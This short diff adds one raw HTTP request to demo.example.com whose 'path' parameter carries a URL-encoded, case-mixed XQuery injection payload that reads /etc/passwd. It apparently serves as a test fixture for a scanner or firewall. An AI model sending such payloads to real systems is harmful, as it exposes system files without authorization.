@@ -1,0 +1,4 @@
+GET /a?path=fOr%20$U%20iN%20dOc('/EtC/pAsSwD')%20rEtUrN%20$u HTTP/1.1
+Host: demo.example.com
+Connection: close
+
